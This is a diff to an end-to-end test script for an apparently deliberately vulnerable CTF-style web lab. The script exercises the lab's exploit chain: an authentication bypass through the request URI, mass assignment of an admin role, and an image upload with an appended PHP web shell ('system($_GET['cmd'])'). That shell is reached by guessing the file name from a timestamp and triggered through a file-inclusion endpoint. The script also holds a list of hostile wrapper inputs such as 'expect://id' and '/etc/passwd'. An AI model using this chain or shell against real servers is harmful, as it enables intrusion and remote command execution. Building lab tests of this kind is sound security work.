@@ -39,10 +39,14 @@ def http_get_raw(path, opener=None):
 
 
 def check_normal_paths():
-    for path in ("/index.php", "/profile.php", "/upload.php", "/logout.php", "/header.php"):
+    for path in ("/index.php", "/profile.php", "/upload.php", "/avatar_uploader.php", "/logout.php", "/header.php"):
         status, headers, _ = http_get_raw(path)
         assert status == 302, f"{path} expected 302, got {status}"
         assert "login.php" in headers.get("Location", ""), f"{path} missing login.php redirect"
+
+    # The original auth_check.php checks the complete request URI for login.php.
+    status, _, bypass_body = http_get_raw("/profile.php?next=login.php")
+    assert status == 200 and "Edit Profile" in bypass_body, "Original request-URI session check behavior changed"
 
     status, _, body = http_get_raw("/login.php")
     assert status == 200 and "Sign In" in body
@@ -53,7 +57,19 @@ def check_normal_paths():
     status, _, body = http_get_raw("/image.php?img=images/user-icon.png")
     assert status == 200 and len(body) > 50
 
-    for bad in ("../etc/passwd", "/etc/passwd", "file:///etc/passwd"):
+    for bad in (
+        "../etc/passwd",
+        "/etc/passwd",
+        "php://input",
+        "phar://archive.phar/file",
+        "zip://archive.zip#file",
+        "ftp://example.invalid/file",
+        "file:///etc/passwd",
+        "http://example.invalid/file",
+        "data://text/plain,hello",
+        "expect://id",
+        "https://example.invalid/file",
+    ):
         status, _, body = http_get_raw(f"/image.php?img={urllib.parse.quote(bad)}")
         assert "Hacking attempt detected!" in body, f"Filter failed on {bad}"
     print("normal_paths_and_filter passed")
@@ -99,16 +115,21 @@ def check_timing_and_login():
     with opener.open(login_req, timeout=10) as resp:
         body = resp.read().decode("utf-8")
         assert "You are logged in as user" in body, body
+
+    with opener.open(f"{BASE_URL}/profile.php", timeout=10) as resp:
+        profile = resp.read().decode("utf-8")
+        assert "js/profile.js" in profile and "Update" in profile, profile
     print("timing_and_login passed")
     return opener
 
 
 def check_mass_assignment_and_www_data(opener):
-    # Without role=1, upload.php redirects to index.php
-    with opener.open(f"{BASE_URL}/upload.php", timeout=10) as resp:
-        assert "Admin Panel" not in resp.read().decode("utf-8")
+    # A normal staff session cannot access the avatar uploader.
+    with opener.open(f"{BASE_URL}/avatar_uploader.php", timeout=10) as resp:
+        page = resp.read().decode("utf-8", errors="replace")
+        assert "Upload avatar" not in page, page
 
-    # Mass assignment role=1
+    # Mass assignment changes the current session role, not the stored user record.
     upd_req = urllib.request.Request(
         f"{BASE_URL}/profile_update.php",
         data=urllib.parse.urlencode({
@@ -123,15 +144,45 @@ def check_mass_assignment_and_www_data(opener):
     with opener.open(upd_req, timeout=10) as resp:
         data = json.loads(resp.read().decode("utf-8"))
         assert str(data["role"]) == "1", data
+        assert str(data["s"]) == "1", data
 
-    # Upload predictable .jpg payload
+    with opener.open(f"{BASE_URL}/avatar_uploader.php", timeout=10) as resp:
+        page = resp.read().decode("utf-8", errors="replace")
+        assert "Upload avatar" in page and 'action="upload.php"' in page, page
+
     boundary = "----TimingE2EBoundary7MA4YWxkTrZu0gW"
-    payload = b"<?php if(isset($_REQUEST['c'])){ system($_REQUEST['c']); } ?>"
+
+    # The original uploader checks image data with getimagesize(), not just the suffix.
+    invalid = b"<?php echo 'not an image'; ?>"
+    invalid_body = (
+        f"--{boundary}\\r\\n"
+        'Content-Disposition: form-data; name="submit"\\r\\n\\r\\nUpload\\r\\n'
+        f"--{boundary}\\r\\n"
+        'Content-Disposition: form-data; name="fileToUpload"; filename="invalid.jpg"\\r\\n'
+        "Content-Type: image/jpeg\\r\\n\\r\\n"
+    ).encode() + invalid + f"\\r\\n--{boundary}--\\r\\n".encode()
+    invalid_req = urllib.request.Request(
+        f"{BASE_URL}/upload.php",
+        data=invalid_body,
+        headers={"Content-Type": f"multipart/form-data; boundary={boundary}"},
+        method="POST",
+    )
+    with opener.open(invalid_req, timeout=10) as resp:
+        invalid_text = resp.read().decode("utf-8", errors="replace")
+        assert "Invalid file" in invalid_text, invalid_text
+
+    # A real image with appended PHP mirrors the original avatar upload behavior.
+    image = base64.b64decode(
+        "iVBORw0KGgoAAAANSUhEUgAAAAEAAAABCAIAAACQd1PeAAAADUlEQVR4nGP4z8AAAAMBAQDJ/pLvAAAAAElFTkSuQmCC"
+    )
+    payload = image + b"\\n<?php if(isset($_GET['cmd'])){ system($_GET['cmd']); } ?>"
     body = (
-        f"--{boundary}\r\n"
-        'Content-Disposition: form-data; name="fileToUpload"; filename="e2e.jpg"\r\n'
-        "Content-Type: image/jpeg\r\n\r\n"
-    ).encode() + payload + f"\r\n--{boundary}--\r\n".encode()
+        f"--{boundary}\\r\\n"
+        'Content-Disposition: form-data; name="submit"\\r\\n\\r\\nUpload\\r\\n'
+        f"--{boundary}\\r\\n"
+        'Content-Disposition: form-data; name="fileToUpload"; filename="e2e.jpg"\\r\\n'
+        "Content-Type: image/jpeg\\r\\n\\r\\n"
+    ).encode() + payload + f"\\r\\n--{boundary}--\\r\\n".encode()
 
     up_req = urllib.request.Request(
         f"{BASE_URL}/upload.php",
@@ -140,21 +191,19 @@ def check_mass_assignment_and_www_data(opener):
         method="POST",
     )
     with opener.open(up_req, timeout=10) as resp:
-        up_text = resp.read().decode("utf-8")
+        up_text = resp.read().decode("utf-8", errors="replace")
         date_hdr = resp.headers["Date"]
         assert "The file has been uploaded." in up_text, up_text
 
     ts = int(email.utils.parsedate_to_datetime(date_hdr).timestamp())
-    # Check ts and ts-1/ts+1 in case of second boundary
     found_flag = None
     for cand_ts in (ts, ts - 1, ts + 1):
         fname = hashlib.md5(f"$file_hash{cand_ts}".encode()).hexdigest() + "_e2e.jpg"
-        rce_req = urllib.request.Request(
-            f"{BASE_URL}/image.php?img=images/uploads/{fname}",
-            data=urllib.parse.urlencode({"c": "cat /var/www/.private/www_data.flag"}).encode(),
-            method="POST",
-        )
-        with opener.open(rce_req, timeout=10) as resp:
+        params = urllib.parse.urlencode({
+            "img": f"images/uploads/{fname}",
+            "cmd": "cat /var/www/.private/www_data.flag",
+        })
+        with urllib.request.urlopen(f"{BASE_URL}/image.php?{params}", timeout=10) as resp:
             txt = resp.read().decode("utf-8", errors="replace").strip()
             if MANIFEST["www_data"] in txt:
                 found_flag = fname
@@ -164,13 +213,25 @@ def check_mass_assignment_and_www_data(opener):
     return found_flag
 
 
-def web_exec(opener, fname, cmd):
-    req = urllib.request.Request(
-        f"{BASE_URL}/image.php?img=images/uploads/{fname}",
-        data=urllib.parse.urlencode({"c": cmd}).encode(),
+def check_role_is_session_only():
+    jar = http.cookiejar.CookieJar()
+    fresh = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(jar))
+    login_req = urllib.request.Request(
+        f"{BASE_URL}/login.php?login=true",
+        data=urllib.parse.urlencode({"user": "aaron", "password": "aaron"}).encode(),
         method="POST",
     )
-    with opener.open(req, timeout=10) as resp:
+    with fresh.open(login_req, timeout=10) as resp:
+        resp.read()
+    with fresh.open(f"{BASE_URL}/avatar_uploader.php", timeout=10) as resp:
+        page = resp.read().decode("utf-8", errors="replace")
+        assert "Upload avatar" not in page, "Role was incorrectly persisted to the user record"
+    print("session_only_role passed")
+
+
+def web_exec(opener, fname, cmd):
+    params = urllib.parse.urlencode({"img": f"images/uploads/{fname}", "cmd": cmd})
+    with opener.open(f"{BASE_URL}/image.php?{params}", timeout=10) as resp:
         return resp.read().decode("utf-8", errors="replace")
 
 
@@ -183,6 +244,14 @@ def check_user_and_root(opener, fname):
         zip_path = tmp_path / "backup.zip"
         zip_path.write_bytes(zip_bytes)
         subprocess.run(["unzip", "-q", str(zip_path), "-d", str(tmp_path)], check=True)
+        backup_root = tmp_path / "backup"
+        for required in (
+            "auth_check.php",
+            "admin_auth_check.php",
+            "avatar_uploader.php",
+            "js/profile.js",
+        ):
+            assert (backup_root / required).is_file(), f"Source backup missing {required}"
         git_log = subprocess.check_output(
             ["git", "-C", str(tmp_path / "backup"), "log", "-p"], text=True
         )
@@ -248,6 +317,7 @@ def main():
     check_lfi_source()
     opener = check_timing_and_login()
     fname = check_mass_assignment_and_www_data(opener)
+    check_role_is_session_only()
     check_user_and_root(opener, fname)
     print("ALL TIMING E2E CHECKS PASSED")
 
